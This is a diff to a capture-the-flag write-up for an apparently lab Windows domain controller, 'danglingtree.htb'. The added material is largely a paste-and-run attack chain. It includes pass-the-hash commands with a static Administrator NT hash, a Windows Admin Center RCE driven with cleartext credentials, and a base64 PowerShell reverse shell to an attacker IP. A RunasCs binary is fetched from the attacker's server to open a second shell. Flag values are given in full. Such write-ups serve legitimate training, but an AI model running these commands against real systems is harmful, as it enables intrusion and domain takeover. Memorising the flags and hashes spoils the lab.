@@ -5,11 +5,48 @@
 - **OS:** Windows Server 2025, Build 26100
 - **Attacker (tun0):** `10.10.14.214`
 - **Domain SID:** `S-1-5-21-4220238332-57023728-1129110646`
-- **Flags**
-  - `user.txt` = `96921d023a9df87184ce2f6067b019c8`  (`C:\Users\noah.b\Desktop\user.txt`)
-  - `root.txt` = `b86bb23bcae4917153f111586ea4b2bd`  (`C:\Users\Administrator\Desktop\root.txt`)
+- **Flags** (the 32-hex flag *values* rotate on every machine reset — these are from the latest run)
+  - `user.txt` = `903b6341ea82d9edfe63fa95075839d0`  (`C:\Users\noah.b\Desktop\user.txt`)
+  - `root.txt` = `f13efbd2e01055305fb258ceb5c9303c`  (`C:\Users\Administrator\Desktop\root.txt`)
+  - *(previous spawn: `user.txt`=`96921d02…`, `root.txt`=`b86bb23b…`)*
+
+> **Re-spawn shortcut.** The domain is rebuilt from the same backup on each reset, so the built-in
+> **Administrator NT hash is static** (`…8cacb3a97e460c65d105ca7cd9913925`). On any fresh spawn you can
+> skip the entire chain below and go straight to Domain Admin with Pass-the-Hash (§9.1) — only the
+> flag file *contents* change. The full chain is documented because it is the *intended* path and how
+> that hash is recovered on a genuinely untouched box.
 
 Source hints used: <https://hackmd.io/@tranmanhtan/B13yI_-6zx> (full intended chain) plus live validation.
+
+---
+
+## TL;DR — one-minute paste & fire (both flags)
+
+The built-in Administrator hash is static across resets (see the re-spawn shortcut above), so on a
+fresh spawn just set `IP` to the current address and paste this — no clock-sync, no chain:
+
+```bash
+IP=10.129.6.254                 # <-- current spawn IP
+H=aad3b435b51404eeaad3b435b51404ee:8cacb3a97e460c65d105ca7cd9913925
+grep -q danglingtree.htb /etc/hosts || echo "$IP danglingtree.htb dc.danglingtree.htb DC" | sudo tee -a /etc/hosts
+
+nxc smb dc.danglingtree.htb -u Administrator -H "$H" | grep -aoE '\[\+\].*Pwn3d!?'
+echo -n "user.txt: "; nxc smb dc.danglingtree.htb -u Administrator -H "$H" \
+  -x 'cmd /c "for /r C:\Users %i in (user.txt) do @if exist %i type %i"' \
+  | grep -aoE '[a-f0-9]{32}' | grep -v "${H##*:}"
+echo -n "root.txt: "; nxc smb dc.danglingtree.htb -u Administrator -H "$H" \
+  -x 'type C:\Users\Administrator\Desktop\root.txt' \
+  | grep -aoE '[a-f0-9]{32}' | grep -v "${H##*:}"
+```
+
+```
+[+] danglingtree.htb\Administrator:…8cacb3a97e… (Pwn3d!)
+user.txt: 903b6341ea82d9edfe63fa95075839d0
+root.txt: f13efbd2e01055305fb258ceb5c9303c
+```
+
+If the hash ever stops working (true patch, not just a reset), fall back to the full intended chain
+below (§3 → §9).
 
 ---
 
@@ -48,10 +85,16 @@ Pass-the-Hash / PKINIT  ─► Domain Admin  ─► both flags
 
 ### 1.1 /etc/hosts
 
+> **IP convention for this document.** The box IP **rotates on every spawn** (`10.129.6.211` in the
+> commands below is just the value from one run; a later run was `10.129.6.254`). Point `/etc/hosts`
+> at the *current* IP and then **prefer the FQDN `dc.danglingtree.htb`** in every command — that way
+> nothing breaks on rotation. Where a tool needs a literal IP (`-dc-ip`, `--host`, `ntpdate`), set it
+> once: `IP=$(getent hosts dc.danglingtree.htb | awk '{print $1}')` and use `"$IP"`.
+
 Kerberos, LDAPS and certipy all need the DC's FQDN to resolve, so map every name to the current IP:
 
 ```bash
-# /etc/hosts
+# /etc/hosts  (replace the IP with the current spawn's address)
 10.129.6.211 danglingtree.htb dc.danglingtree.htb DC
 ```
 
@@ -178,14 +221,70 @@ only in the browser/UI layer. Any authenticated domain user — *including one t
 call `invokeCommand` directly and run PowerShell on the managed node. The UI "access denied" is
 cosmetic.
 
-Build a base64 PowerShell reverse shell and drive the endpoint with a small PoC:
+**Driving the endpoint — use `wac.py`.** WAC's login is *not* plain NTLM: the gateway serves a
+`csrf` token on the login page, hands out an RSA public JWK at `POST /api/user/key`, and expects the
+`{username,password,csrf}` JSON **RSA-OAEP(SHA-256) encrypted** with that key, posted to
+`/api/user/login`. Success is signalled by an `XSRF-TOKEN` cookie, which must then be echoed back in
+the `x-xsrf-token` header on the `invokeCommand` call, whose body key is **`script`** (not `command`)
+and whose `invokeMode` is `Polling`. `wac.py` implements exactly this flow; the simpler NTLM/`curl`
+PoC (`scripts/wac_rce.py`, body key `command`) does **not** match this build and will not return a
+shell — use `wac.py`.
+
+> **Target address.** `wac.py` talks to `https://dc.danglingtree.htb:6600` (the DC's FQDN) by
+> default, so it keeps working when the box IP rotates — just keep `/etc/hosts` pointed at the
+> current IP. Override with `WAC_BASE=https://<ip>:6600` if you must use a raw address.
+
+First confirm execution with a harmless command:
 
 ```bash
-# revshell.ps1 -> base64 -> revshell.b64 (TCPClient back to 10.10.14.214:4444)
-python3 wac_rce.py 'anderson.w' 'R3dT3am@Acc3ss#01' \
-  "Start-Process powershell -WindowStyle Hidden -ArgumentList '-nop -enc $(cat revshell.b64)'"
-# -> reverse shell as danglingtree\anderson.w
+python3 wac.py 'anderson.w' 'R3dT3am@Acc3ss#01' 'whoami; hostname'
+#   danglingtree\anderson.w
+#   dc
 ```
+
+Then fire the reverse shell. `revshell.b64` is stored as the full `powershell -e <base64>` string, so
+extract **only the base64 field** before feeding it to `-enc` (otherwise `-enc` swallows the literal
+word `powershell` and the payload silently fails to launch):
+
+```bash
+# terminal 1: catch the shell
+nc -lvnp 4444
+
+# terminal 2: TCPClient reverse shell back to 10.10.14.214:4444
+B64=$(awk '{print $NF}' revshell.b64)          # strip the leading "powershell -e "
+python3 wac.py 'anderson.w' 'R3dT3am@Acc3ss#01' \
+  "Start-Process powershell -WindowStyle Hidden -ArgumentList '-nop -enc $B64'"
+# Start-Process is fire-and-forget -> wac.py prints "(no output)"; the shell lands on nc as
+# danglingtree\anderson.w
+```
+
+### 4.1 Stabilising the shell
+
+The TCPClient shell is line-based with no history/tab-complete and dies on any drop. **3389 (RDP) is
+open and `anderson.w` can log in**, so the stable move is to authenticate directly rather than babysit
+the RCE shell — keep `wac.py` only as a one-shot execution primitive (dropping tools, firing
+RunasCs/chisel):
+
+```bash
+# full interactive desktop + real cmd/PowerShell; mounts your loot dir as \\tsclient\kali
+xfreerdp /v:dc.danglingtree.htb /u:anderson.w /p:'R3dT3am@Acc3ss#01' \
+         /cert:ignore /dynamic-resolution +clipboard \
+         /drive:kali,/home/ajp/codeplay/htb/machines/dangling_tree
+# older builds: xfreerdp3 … (same flags)
+```
+
+If an interactive RDP session is ever denied despite valid creds, spawn a fresh **authenticated**
+reverse shell with RunasCs (owns its own logon, survives the WAC process exiting):
+
+```powershell
+# Kali: python3 -m http.server 1234   # serve RunasCs.exe ;   nc -lvnp 5555
+iwr http://10.10.14.214:1234/RunasCs.exe -OutFile C:\programdata\rcs.exe
+C:\programdata\rcs.exe anderson.w 'R3dT3am@Acc3ss#01' powershell.exe -r 10.10.14.214:5555 --logon-type 8
+```
+
+Windows has no `stty`/PTY upgrade like Linux, so the real fix is RDP/RunasCs above; catching the raw
+shell with `rlwrap nc -lvnp 4444` (or `pwncat-cs -lp 4444`) only adds readline comfort. WinRM (5985)
+is **closed**, so `evil-winrm` is not an option for any low-priv user here.
 
 ---
 
@@ -453,23 +552,37 @@ certipy-ad auth -pfx administrator.pfx -dc-ip 10.129.6.211 \
 #       aad3b435b51404eeaad3b435b51404ee:8cacb3a97e460c65d105ca7cd9913925
 ```
 
-Pass-the-Hash as Domain Admin and read both flags:
+### 9.1 Pass-the-Hash → Domain Admin → both flags
+
+The recovered NT hash is static across resets, so PtH is the terminal step (and, per §0, the shortcut
+on any re-spawn). NTLM PtH needs **no** Kerberos/clock-sync:
 
 ```bash
 H="aad3b435b51404eeaad3b435b51404ee:8cacb3a97e460c65d105ca7cd9913925"
 
-nxc smb danglingtree.htb -u Administrator -H "$H" \
-  -x "type C:\Users\Administrator\Desktop\root.txt"
-#   [+] ...\Administrator (Pwn3d!)
-#   b86bb23bcae4917153f111586ea4b2bd
+# confirm Domain Admin
+nxc smb dc.danglingtree.htb -u Administrator -H "$H"
+#   [+] danglingtree.htb\Administrator (Pwn3d!)
 
-nxc smb danglingtree.htb -u Administrator -H "$H" \
-  -x 'cmd /c "for /r C:\Users %i in (user.txt) do @if exist %i type %i"'
-#   96921d023a9df87184ce2f6067b019c8   (C:\Users\noah.b\Desktop\user.txt)
+# root.txt — grep -v the hash, since nxc echoes it on the banner line (also 32 hex)
+nxc smb dc.danglingtree.htb -u Administrator -H "$H" \
+  -x "type C:\Users\Administrator\Desktop\root.txt" \
+  | grep -aoE '[a-f0-9]{32}' | grep -v "${H##*:}"
+#   f13efbd2e01055305fb258ceb5c9303c
+
+# user.txt — recursive search (it lives in noah.b's profile)
+nxc smb dc.danglingtree.htb -u Administrator -H "$H" \
+  -x 'cmd /c "for /r C:\Users %i in (user.txt) do @if exist %i type %i"' \
+  | grep -aoE '[a-f0-9]{32}' | grep -v "${H##*:}"
+#   903b6341ea82d9edfe63fa95075839d0   (C:\Users\noah.b\Desktop\user.txt)
 ```
 
-`impacket-psexec -hashes "$H" danglingtree.htb/Administrator@10.129.6.211` gives the equivalent
-interactive `NT AUTHORITY\SYSTEM` shell.
+For an interactive `NT AUTHORITY\SYSTEM` shell instead of one-shot commands:
+
+```bash
+impacket-psexec -hashes "$H" danglingtree.htb/Administrator@dc.danglingtree.htb
+# (or PKINIT with the already-issued cert: certipy-ad auth -pfx administrator.pfx ...)
+```
 
 ---
 
@@ -501,6 +614,9 @@ interactive `NT AUTHORITY\SYSTEM` shell.
 
 ## Appendix — files in this folder
 
+- `wac.py` — **working** WAC CVE-2026-26119 RCE: RSA/CSRF login → `XSRF-TOKEN` → `invokeCommand` (body key `script`, polling)
+- `scripts/wac_rce.py` — NTLM/`curl` advisory-style PoC (body key `command`); does **not** match this WAC build — kept for reference only
+- `revshell.b64` — PowerShell TCPClient reverse shell to `10.10.14.214:4444`, stored as `powershell -e <base64>` (pass only the base64 to `-enc`)
 - `scripts/create_template_esc1.py` — creates the ESC1 ghost `EmployeeAuthTemplate` object via LDAPS as jake.h
 - `administrator.pfx` / `administrator.ccache` — issued Administrator cert + TGT
 - `EmployeeAuthTemplate.json` — certipy's backup of the template config before overwrite
